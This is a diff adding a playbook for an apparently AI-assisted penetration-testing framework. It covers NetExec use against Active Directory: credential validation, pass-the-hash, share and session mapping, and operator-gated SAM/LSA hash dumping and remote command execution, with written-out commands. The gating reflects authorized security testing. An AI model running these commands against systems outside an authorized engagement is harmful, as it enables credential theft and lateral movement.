@@ -1,0 +1,106 @@
+---
+name: ad-netexec
+description: "Validate and use Active Directory credentials with NetExec: authentication checks, share and session mapping, and approved post-authentication actions. Dumping SAM/LSA/NTDS and remote execution are gated. Triggers: 'netexec', 'nxc', 'crackmapexec', 'credential validation', 'pass the hash', 'smb shares', 'winrm', 'sam dump', 'lsa dump', 'ntds', 'ad-netexec'."
+attack: [T1021.002, T1110]
+risk: high
+intensity: [stealth, balanced, aggressive]
+---
+
+# NetExec Operations
+
+The authentication and lateral-validation workhorse. This playbook covers
+credential validation and read-only post-auth mapping; dumps and execution are
+separate gates because they change the risk profile immediately.
+
+## Preconditions
+
+- Engagement initialized; target hosts in `scope.txt`
+- `engagement-conventions` read
+- Credentials from the operator or from approved findings
+- Lockout policy known before any spraying (see `cred-bruteforce` Phase 1)
+- `kratos-tools` sandbox up
+
+## Phases
+
+### Phase 1 — Validate credentials
+
+```bash
+# host level: one PowerShell-safe line
+docker exec kratos-tools bash -lc 'nxc smb TARGET -u USER -p PASS -d DOMAIN.LOCAL 2>&1 | tee /workspace/logs/ad-netexec/auth-check.txt'
+```
+
+Markers: `[+]` valid, `(Pwn3d!)` local admin. Record per-host auth results and
+admin flags. Pass-the-hash is the same check with `-H NTHASH`.
+
+### Phase 2 — Read-only post-auth mapping
+
+```bash
+docker exec kratos-tools bash -lc 'nxc smb TARGET -u USER -p PASS -d DOMAIN.LOCAL --shares --sessions --loggedon-users --local-groups 2>&1 | tee /workspace/logs/ad-netexec/mapping.txt'
+docker exec kratos-tools bash -lc 'nxc winrm TARGET -u USER -p PASS -d DOMAIN.LOCAL 2>&1 | tee /workspace/logs/ad-netexec/winrm.txt'
+docker exec kratos-tools bash -lc 'nxc ldap DC-IP -u USER -p PASS -d DOMAIN.LOCAL --trusted-for-delegation --password-not-required 2>&1 | tee /workspace/logs/ad-netexec/ldap-flags.txt'
+```
+
+This feeds `ad-privesc-lateral` with delegation, admin, and session data.
+
+### Phase 3 — Approved dumps (gated)
+
+Only after explicit operator instruction:
+
+```bash
+# gated: SAM/LSA on a Pwn3d host
+docker exec kratos-tools bash -lc 'nxc smb TARGET -u ADMIN -p PASS --sam --lsa 2>&1 | tee /workspace/logs/ad-netexec/sam-lsa.txt'
+```
+
+Record hashes in the engagement store (gitignored); never in the report body.
+
+### Phase 4 — Approved execution (gated)
+
+```bash
+# gated: command execution via WMI/WinRM
+docker exec kratos-tools bash -lc 'nxc smb TARGET -u ADMIN -p PASS -x "whoami /all" 2>&1 | tee /workspace/logs/ad-netexec/exec.txt'
+```
+
+The command must remain a marker (`whoami`, `hostname`, `id`); anything else
+routes to the post-exploit playbooks.
+
+## Expected output
+
+- Auth matrix: valid credentials, admin hosts, WinRM reachability
+- Share/session/delegation inventory
+- Approved dumps and marker execution output (if gates passed)
+
+## Evidence
+
+`evidence/ad-netexec-<target>/`: auth results, mapping output, and README.
+Hashes go to `logs/` (gitignored), referenced but not printed.
+
+## PoC
+
+**Validation + marker execution:**
+
+- One valid authentication per credential (proven, then stopped)
+- `whoami` / `hostname` output from an approved execution
+- No dumps unless the gate is passed
+
+Demonstrate, document, stop.
+
+## Escalation gate
+
+| Capability reached | Route | Requires |
+|---|---|---|
+| SAM/LSA/NTDS dumping | this playbook, gated phase | explicit operator instruction |
+| Remote command execution beyond markers | `net-reverse-shells` / post-exploit | explicit operator instruction |
+| Password spraying with found users | `cred-bruteforce` | explicit operator instruction + policy check |
+| Share content access | `ad-recon-enum` share path | explicit operator instruction |
+
+## Next phase
+
+- → `ad-privesc-lateral` with the mapping data
+- → `ad-kerberos` for ticket attacks
+- → `report-generation`
+
+## References
+
+- NetExec: https://www.netexec.wiki/
+- Impacket: https://github.com/fortra/impacket
+- red-book Active Directory (further reading, not copied): https://red.infiltr8.io/redbook/ad/
